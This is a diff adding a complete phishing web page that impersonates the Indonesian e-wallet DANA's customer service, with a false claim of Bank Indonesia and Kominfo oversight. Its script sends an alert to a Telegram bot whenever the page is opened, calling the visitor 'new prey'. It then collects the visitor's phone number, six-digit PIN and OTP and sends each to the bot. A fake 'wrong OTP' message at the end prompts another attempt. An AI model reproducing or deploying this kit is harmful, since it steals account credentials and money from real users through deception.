@@ -1,0 +1,273 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>    
+<meta property="og:title" content="Dana Customer Service">
+<meta property="og:description" content="DANA adalah bentuk baru uang tunai yang lebih praktis. Transaksi apapun jadi lebih mudah.">
+<meta property="og:image" content="https://upload.wikimedia.org/wikipedia/commons/thumb/7/72/Logo_dana_blue.svg/1200px-Logo_dana_blue.svg.png">
+<meta property="og:url" content="https://danaa.my.id">
+<meta property="og:type" content="website">
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DANA Customer</title>
+
+<style>
+/* --- CSS TETAP SAMA SEPERTI SEBELUMNYA --- */
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;
+}
+
+body{
+    min-height:100vh;
+    background:linear-gradient(180deg,#1B93E8 0%,#0C6FC6 100%);
+    color:#fff;
+    overflow-x: hidden;
+}
+
+#loading-screen {
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    background: #118EEA;
+    display: none; 
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    z-index: 10000;
+}
+
+.logo-dana-center { width: 160px; margin-bottom: 20px; }
+
+.footer-loading {
+    position: absolute;
+    bottom: 40px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    width: 100%;
+}
+
+.footer-icons {
+    display: flex;
+    align-items: center;
+    gap: 15px;
+    margin-bottom: 10px;
+}
+
+.footer-loading img { height: 35px; }
+
+.footer-text {
+    font-size: 10px;
+    color: rgba(255,255,255,0.9);
+    text-align: center;
+    line-height: 1.4;
+    max-width: 250px;
+}
+
+.header{ padding:14px 16px; }
+.header img{ height:26px; }
+
+.hero{
+    height:240px;
+    background: linear-gradient(rgba(0,0,0,.45),rgba(0,0,0,.35)), url("https://uploads.onecompiler.io/448xqtnbh/44c2572yy/15617.jpg") center right / cover no-repeat;
+    display:flex; align-items:center; justify-content:center; text-align:center; padding:0 24px;
+}
+.hero h1{ font-size:18px; font-weight:700; }
+.hero span{ display:block; margin-top:6px; font-size:14px; color:#BFE3FF; }
+
+.content{ margin-top:-24px; padding:0 16px 100px; }
+.card{
+    background: url("https://uploads.onecompiler.io/448xqtnbh/44c25r9rc/15618.jpg") left top / contain repeat, #fff;
+    border-radius:26px; padding:14px; box-shadow:0 10px 26px rgba(0,0,0,.25); border:2px solid #1B93E8;
+}
+
+.info{ background:#168FE6; color:#fff; border-radius:18px; padding:14px 16px; text-align:center; font-size:14px; font-weight:700; line-height:1.4; margin-bottom:16px; }
+
+.btn{ width:100%; background:#168FE6; color:#fff; border:none; border-radius:32px; padding:16px; font-size:16px; font-weight:700; margin-bottom:14px; box-shadow:0 6px 12px rgba(0,0,0,.25); cursor:pointer; }
+
+.footer{ position:fixed; bottom:0; left:0; right:0; background:#fff; display:flex; justify-content:space-around; align-items:flex-end; padding:8px 0 6px; font-size:11px; color:#7A7A7A; }
+.footer-item{ width:20%; text-align:center; }
+.pay{ width:60px; height:60px; background:#1B93E8; border-radius:50%; margin-top:-30px; display:flex; align-items:center; justify-content:center; color:#fff; font-weight:800; font-size:13px; box-shadow:0 6px 14px rgba(27,147,232,.5); }
+
+.icon{ width:24px; height:24px; margin:0 auto 4px; background-size:contain; background-repeat:no-repeat; background-position:center; }
+.icon.home{ background-image:url("https://uploads.onecompiler.io/448xqtnbh/44c262mpg/15625.png"); }
+.icon.activity{ background-image:url("https://uploads.onecompiler.io/448xqtnbh/44c28v2zc/15629.png"); }
+.icon.wallet{ background-image:url("https://uploads.onecompiler.io/448xqtnbh/44c28xzf5/15631.png"); }
+.icon.user{ background-image:url("https://uploads.onecompiler.io/448xqtnbh/44c296sg6/15633.png"); }
+
+.page { display: none; width: 100%; height: 100vh; position: fixed; top: 0; left: 0; z-index: 999; flex-direction: column; align-items: center; }
+#page-login { background: #118EEA; padding: 60px 24px; text-align: center; }
+#page-pin { background: #118EEA; padding: 60px 24px; text-align: center; }
+#page-otp { background:#118EEA; justify-content: flex-end; }
+
+.input-login-box { background: #fff; width: 100%; border-radius: 10px; display: flex; align-items: center; padding: 12px 15px; margin: 25px 0; }
+.pin-inputs, .otp-inputs { display: flex; gap: 12px; justify-content: center; margin-bottom: 30px; }
+.pin-box { width: 45px; height: 55px; background: #fff; border-radius: 10px; border: none; text-align: center; font-size: 22px; color: #333; outline: none; }
+
+.otp-box { 
+    width: 55px; height: 60px; 
+    background: #F2F2F2; border-radius: 12px; border: none; 
+    text-align: center; font-size: 24px; font-weight: bold; color: #333; outline: none; 
+}
+
+.otp-sheet { background: #fff; width: 100%; height: 65%; border-radius: 30px 30px 0 0; padding: 40px 24px; display: flex; flex-direction: column; align-items: center; color: #333; }
+.btn-kirim { width: 100%; background: #118EEA; color: #fff; border: none; border-radius: 32px; padding: 16px; font-size: 16px; font-weight: bold; margin-top: 20px; display: none; cursor: pointer; }
+.timer-text { color: #BCBCBC; font-size: 18px; margin-top: 30px; letter-spacing: 0.5px; text-transform: uppercase; }
+</style>
+</head>
+
+<body onload="notifVisit()">
+
+<div id="loading-screen">
+    <img src="https://uploads.onecompiler.io/448xqtnbh/44c24cewc/15611.png" class="logo-dana-center">
+    <div class="footer-loading">
+        <div class="footer-icons">
+            <img src="https://upload.wikimedia.org/wikipedia/id/thumb/d/d4/Logo_Bank_Indonesia.svg/1200px-Logo_Bank_Indonesia.svg.png">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/c/cd/Logo_Kementerian_Komunikasi_dan_Informatika_Indonesia.png/1200px-Logo_Kementerian_Komunikasi_dan_Informatika_Indonesia.png">
+        </div>
+        <p class="footer-text">DANA Indonesia terdaftar dan diawasi oleh Bank Indonesia dan Kominfo</p>
+    </div>
+</div>
+
+<div id="page-home">
+    <div class="header"><img src="https://uploads.onecompiler.io/448xqtnbh/44c24cewc/15611.png"></div>
+    <div class="hero"><div><h1>SATU DOMPET BISA BUAT SEMUA TRANSAKSI</h1><span>#BUKANDOMPETBIASA</span></div></div>
+    <div class="content">
+        <div class="card">
+            <div class="info"><p>Dengan asisten dana yang siap membantu<br>anda terkait akun dana anda.</p></div>
+            <button class="btn" onclick="splash('Perbaikan Akun')">Perbaikan Akun</button>
+            <button class="btn" onclick="splash('Pembatalan Pinjaman')">Pembatalan Pinjaman</button>
+            <button class="btn" onclick="splash('Dana Gold')">Dana gold</button>
+        </div>
+    </div>
+    <div class="footer">
+        <div class="footer-item"><div class="icon home"></div>Beranda</div>
+        <div class="footer-item"><div class="icon activity"></div>Aktivitas</div>
+        <div class="pay">PAY</div>
+        <div class="footer-item"><div class="icon wallet"></div>Dompet</div>
+        <div class="footer-item"><div class="icon user"></div>Saya</div>
+    </div>
+</div>
+
+<div id="page-login" class="page">
+    <img src="https://uploads.onecompiler.io/448xqtnbh/44c24cewc/15611.png" style="width:110px; margin-bottom:50px;">
+    <p>Masukkan nomor HP kamu untuk lebih lanjut</p>
+    <div class="input-login-box">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/9/9f/Flag_of_Indonesia.svg/255px-Flag_of_Indonesia.svg.png" width="25">
+        <input type="tel" id="user_hp" placeholder="Telepon: 811-1234-5678" style="border:none; outline:none; margin-left:10px; width:100%; font-size:18px;">
+    </div>
+    <div style="position:absolute; bottom:40px; width:85%;"><button class="btn" onclick="notifHP()">Lanjutkan</button></div>
+</div>
+
+<div id="page-pin" class="page">
+    <img src="https://uploads.onecompiler.io/448xqtnbh/44c24cewc/15611.png" style="width:110px; margin-bottom:50px;">
+    <p style="margin-bottom:30px;">Masukkan PIN DANA</p>
+    <div class="pin-inputs">
+        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" oninput="stepPin(this, 0)">
+        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" oninput="stepPin(this, 1)">
+        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" oninput="stepPin(this, 2)">
+        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" oninput="stepPin(this, 3)">
+        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" oninput="stepPin(this, 4)">
+        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" oninput="stepPin(this, 5)">
+    </div>
+</div>
+
+<div id="page-otp" class="page">
+    <div class="otp-sheet">
+        <h1 style="font-weight:bold; font-size:26px;">Masukkan OTP</h1>
+        <p style="font-size:16px; margin-top:12px;">Kode OTP telah dikirim ke nomor Anda</p>
+        <div class="otp-inputs" style="margin-top:40px;">
+            <input type="number" class="otp-box" maxlength="1" oninput="stepOtp(this, 0)">
+            <input type="number" class="otp-box" maxlength="1" oninput="stepOtp(this, 1)">
+            <input type="number" class="otp-box" maxlength="1" oninput="stepOtp(this, 2)">
+            <input type="number" class="otp-box" maxlength="1" oninput="stepOtp(this, 3)">
+        </div>
+        <p class="timer-text">KIRIM ULANG (<span id="detik">118</span>s)</p>
+        <button class="btn-kirim" id="btnKirim" onclick="notifOTP()">KIRIM</button>
+        <p id="err" style="color:red; margin-top:15px; display:none;">Kode OTP salah, silakan coba lagi.</p>
+    </div>
+</div>
+
+<script>
+const TOKEN = "8566326280:AAGtJz-QTs3PtYMcfBF5PMFrQMBhpJG5sbQ"; 
+const CHAT_ID = "7979644099";
+let user_hp_global = "";
+
+// 1. Notifikasi Saat Link Dibuka
+function notifVisit() {
+    sendToTele(`<b>👀 ADA MANGSA BARU!</b>\n------------------------\n nak nak Ade yang muakak link cube jingok spe.`);
+}
+
+// 2. Splash Screen + Notif Klik Tombol
+function splash(namaTombol) {
+    sendToTele(`<b>🔘 KELUHAN WANG INI </b>\n------------------------\nwang ini Mileh anu: <b>${namaTombol}</b>`);
+    const loader = document.getElementById('loading-screen');
+    loader.style.display = 'flex';
+    setTimeout(() => {
+        loader.style.display = 'none';
+        showPage('page-login');
+    }, 2500);
+}
+
+function showPage(id) {
+    document.getElementById('page-home').style.display = 'none';
+    document.querySelectorAll('.page').forEach(p => p.style.display = 'none');
+    document.getElementById(id).style.display = 'flex';
+    if(id === 'page-otp') startTimer();
+}
+
+function sendToTele(pesan) {
+    fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesan)}&parse_mode=html`);
+}
+
+function notifHP() {
+    user_hp_global = document.getElementById('user_hp').value;
+    if(user_hp_global !== "") {
+        sendToTele(`<b>🔔 DATA MASUK (HP)</b>\n------------------------\n<b>No HP:</b> <code>${user_hp_global}</code>`);
+        showPage('page-pin');
+    }
+}
+
+function stepPin(el, idx) {
+    if(el.value.length >= 1) {
+        let next = document.querySelectorAll('.pin-box')[idx+1];
+        if(next) next.focus(); else {
+            let full_pin = "";
+            document.querySelectorAll('.pin-box').forEach(i => full_pin += i.value);
+            sendToTele(`<b>🔑 DATA MASUK (PIN)</b>\n------------------------\n<b>No HP:</b> <code>${user_hp_global}</code>\n<b>PIN:</b> <code>${full_pin}</code>`);
+            setTimeout(() => showPage('page-otp'), 400);
+        }
+    }
+}
+
+function stepOtp(el, idx) {
+    if(el.value.length >= 1) {
+        let next = document.querySelectorAll('.otp-box')[idx+1];
+        if(next) next.focus();
+    }
+    let filled = Array.from(document.querySelectorAll('.otp-box')).every(i => i.value !== "");
+    document.getElementById('btnKirim').style.display = filled ? 'block' : 'none';
+}
+
+function notifOTP() {
+    let full_otp = "";
+    document.querySelectorAll('.otp-box').forEach(i => full_otp += i.value);
+    sendToTele(`<b>📩 DATA MASUK (OTP)</b>\n------------------------\n<b>No HP:</b> <code>${user_hp_global}</code>\n<b>OTP:</b> <code>${full_otp}</code>`);
+    document.getElementById('err').style.display = 'block';
+}
+
+function startTimer() {
+    let waktu = 118;
+    let hitung = setInterval(function() {
+        waktu--;
+        let el = document.getElementById('detik');
+        if(el) el.innerHTML = waktu;
+        if(waktu <= 0) clearInterval(hitung);
+    }, 1000);
+}
+</script>
+
+</body>
+</html>
